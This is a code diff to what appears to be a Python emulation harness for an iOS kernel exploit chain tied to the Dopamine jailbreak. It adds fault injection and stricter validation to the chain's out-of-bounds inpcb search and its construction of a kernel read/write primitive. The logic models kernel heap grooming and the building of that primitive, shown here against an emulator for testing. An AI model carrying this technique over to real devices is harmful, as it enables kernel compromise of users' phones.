@@ -199,6 +199,7 @@ class OurSwordEmu:
                  arm64e: bool = True, ios19: bool = False,
                  pac_trap: bool = False, oob_hit: bool = True,
                  executable_name: str = "Dopamine", sockets_per_name: int = 2,
+                 foreign_oracle: bool = False,
                  fault: str = "none"):
         self.label = label
         self.kernel = Memory()
@@ -211,6 +212,7 @@ class OurSwordEmu:
         self.oob_hit = oob_hit            # physical adjacency premise
         self.executable_name = executable_name.encode()
         self.sockets_per_name = sockets_per_name
+        self.foreign_oracle = foreign_oracle
         self.fault = fault                # injected fault, see --fault
         self._pac_fault_done = False
 
@@ -260,6 +262,26 @@ class OurSwordEmu:
         # results
         self.pac_traps: List[str] = []
         self.kwrites: List[Tuple[int, int]] = []
+
+        if foreign_oracle:
+            self._plant_foreign_oracle()
+
+    def _plant_foreign_oracle(self) -> None:
+        """Another process' ICMPv6 socket (and its name) in front of ours.
+
+        The kernel heap is shared, so the window can show a name that belongs
+        to somebody else before it shows ours.  The exploit has to reject that
+        candidate and keep scanning.
+        """
+        foreign = self.heap_alloc(INPCB_SIZE)
+        foreign_filter = self.heap_alloc(32)
+        self.kernel.write(foreign + OFF_INPCB_CKSUM,
+                          b"\xff\xff\xff\xff" + b"\xff\xff" + b"\x00\x00")
+        self.kernel.write_u64(foreign + OFF_INPCB_GENCNT, 0xBAADB00B)
+        self.kernel.write_u64(foreign + OFF_INPCB_ICMP6FILT, foreign_filter)
+        name = self.executable_name
+        self.kernel.write(self.heap_next, name + b"\x00" * (16 - len(name)))
+        self.heap_next += 0x20
 
     # -- kernel heap -------------------------------------------------------
 
@@ -336,12 +358,23 @@ class OurSwordEmu:
             return
         # LIST_HEAD: lh_first sits at offset 0
         self.kernel.write_u64(self.list_head, self.inpcbs[n - 1])
+        foreign = None
+        if self.fault == "neighbour":
+            # a foreign socket is spliced in between, so the newer list
+            # neighbour of each of our inpcbs is not one of ours
+            foreign = self.heap_alloc(INPCB_SIZE)
+            self.kernel.write_u64(foreign + OFF_INPCB_GENCNT, 0xBAADB00B)
         for i, pcb in enumerate(self.inpcbs):
             if i + 1 < n:
                 newer = self.inpcbs[i + 1]
-                self.kernel.write_u64(pcb + OFF_INPCB_LIST_PREV,
-                                      newer + self._le_next_slot())
-                self.kernel.write_u64(newer + OFF_INPCB_LIST_NEXT, pcb)
+                if foreign is not None:
+                    self.kernel.write_u64(pcb + OFF_INPCB_LIST_PREV,
+                                          foreign + OFF_INPCB_LIST_NEXT)
+                    self.kernel.write_u64(foreign + OFF_INPCB_LIST_NEXT, pcb)
+                else:
+                    self.kernel.write_u64(pcb + OFF_INPCB_LIST_PREV,
+                                          newer + self._le_next_slot())
+                    self.kernel.write_u64(newer + OFF_INPCB_LIST_NEXT, pcb)
             else:
                 # the newest element points at the head itself
                 self.kernel.write_u64(pcb + OFF_INPCB_LIST_PREV, self.list_head)
@@ -588,39 +621,46 @@ class Chain:
         search_start_idx = 0
         target_found = False
         pcb_start_offset = 0
-        found = -1
+        target_gencnt = 0
+        control_idx = 0
 
-        while True:
+        # Every candidate is validated; a candidate that does not belong to us
+        # is skipped instead of aborting the search.
+        while search_start_idx < OOB_SIZE:
             found = bytes(read_buffer).find(self.executable_name, search_start_idx)
             if found < 0:
                 break
             filter_found = bytes(read_buffer[:found]).rfind(marker)
-            if filter_found >= 0 and filter_found >= OFF_INPCB_ICMP6FILT + 0x8:
-                pcb_start_offset = filter_found - (OFF_INPCB_ICMP6FILT + 0x8)
-                target_found = True
-                break
-            search_start_idx = found + 1
-            if search_start_idx >= OOB_SIZE:
-                break
+            if filter_found < 0 or filter_found < OFF_INPCB_ICMP6FILT + 0x8:
+                search_start_idx = found + 1
+                continue
+
+            candidate_start = filter_found - (OFF_INPCB_ICMP6FILT + 0x8)
+            candidate_gencnt = struct.unpack_from("<Q", read_buffer,
+                                                  candidate_start + OFF_INPCB_GENCNT)[0]
+            try:
+                candidate_idx = self.socket_pcb_ids.index(candidate_gencnt)
+            except ValueError:
+                # a foreign or already freed inpcb
+                search_start_idx = found + 1
+                continue
+            if candidate_idx + 1 >= len(self.socket_pcb_ids):
+                # the last sprayed socket has no newer neighbour to borrow
+                search_start_idx = found + 1
+                continue
+            if candidate_gencnt in self.target_inp_gencnt:
+                search_start_idx = found + 1
+                continue
+
+            pcb_start_offset = candidate_start
+            target_gencnt = candidate_gencnt
+            control_idx = candidate_idx
+            target_found = True
+            break
 
         if not target_found:
             return False
 
-        target_gencnt = struct.unpack_from("<Q", read_buffer,
-                                           pcb_start_offset + OFF_INPCB_GENCNT)[0]
-
-        if target_gencnt == self.socket_pcb_ids[-1]:
-            self.log("    found last PCB, skipped")
-            return False
-
-        try:
-            control_idx = self.socket_pcb_ids.index(target_gencnt)
-        except ValueError:
-            self.log("    found a PCB that is not ours")
-            return False
-
-        if target_gencnt in self.target_inp_gencnt:
-            return False
         self.target_inp_gencnt.append(target_gencnt)
 
         # inp_list.le_prev points at the previous entry's le_next; new inpcbs
@@ -661,6 +701,16 @@ class Chain:
         self.control_socket = sock
         self.rw_socket = emu.fileport_makefd(self.socket_ports[control_idx + 1])
         self.control_idx = control_idx
+
+        # The repointed filter field has to belong to our own rw socket.  If
+        # the newer list neighbour belonged to another process, the primitive
+        # would read and write that process' filter buffer instead of ours.
+        neighbour_gencnt = self.early_kread64(self.rw_socket_pcb + OFF_INPCB_GENCNT)
+        if neighbour_gencnt != self.socket_pcb_ids[control_idx + 1]:
+            self.log("    list neighbour is not our rw socket, aborting")
+            self.control_socket = -1
+            self.rw_socket = -1
+            return False
         return True
 
     # -- step 3: the 32 byte primitive --------------------------------------
@@ -808,6 +858,14 @@ class Chain:
                    self.control_socket_pcb != 0,
                    f"controlSocketPcb={self.control_socket_pcb:#x}")
 
+        # the derived control pcb must be the inpcb the oracle pointed at
+        derived_gencnt = self.early_kread64(self.control_socket_pcb + OFF_INPCB_GENCNT)
+        expected_gencnt = (self.socket_pcb_ids[self.control_idx]
+                           if 0 <= self.control_idx < len(self.socket_pcb_ids) else 0)
+        self.stage("derived control pcb is the inpcb the oracle found",
+                   derived_gencnt == expected_gencnt,
+                   f"derived={derived_gencnt:#x} expected={expected_gencnt:#x}")
+
         ok = self.leak_sockets_forever()
         self.stage("leak_sockets_forever (so_usecount bump)", ok)
 
@@ -857,7 +915,8 @@ def kernel_header_bytes(kernel_path: Optional[Path]) -> Tuple[int, bytes]:
 
 def run_emu(label: str, kernel_path: Optional[Path], socket_count: int,
             search_mappings: int, offsets_per_mapping: int,
-            oob_hit: bool, verbose: bool = True, fault: str = "none") -> bool:
+            oob_hit: bool, verbose: bool = True, fault: str = "none",
+            foreign_oracle: bool = False) -> bool:
     def log(msg: str) -> None:
         if verbose:
             print(msg)
@@ -865,7 +924,7 @@ def run_emu(label: str, kernel_path: Optional[Path], socket_count: int,
     base, header = kernel_header_bytes(kernel_path)
     pac_trap = True   # 18.7.2 and later carry the vm_fault_validate_cs() check
     emu = OurSwordEmu(label, base, header, pac_trap=pac_trap, oob_hit=oob_hit,
-                       fault=fault)
+                       fault=fault, foreign_oracle=foreign_oracle)
     chain = Chain(emu, "Dopamine", log)
 
     print(f"=== {label} ===")
@@ -898,12 +957,15 @@ def main(argv: Optional[List[str]] = None) -> int:
     ap.add_argument("--no-oob", action="store_true",
                     help="model a device where the physical window never hits")
     ap.add_argument("--fault", default="none",
-                    choices=("none", "list", "gencnt", "pac"),
+                    choices=("none", "list", "gencnt", "pac", "neighbour"),
                     help="inject a fault to check that the harness detects it")
+    ap.add_argument("--foreign-oracle", action="store_true",
+                    help="plant another process' inpcb and name in front of ours")
     args = ap.parse_args(argv)
 
     ok = run_emu(args.label, args.kernel, args.sockets, args.mappings,
-                 args.offsets, not args.no_oob, fault=args.fault)
+                 args.offsets, not args.no_oob, fault=args.fault,
+                 foreign_oracle=args.foreign_oracle)
     return 0 if ok else 1
 
 
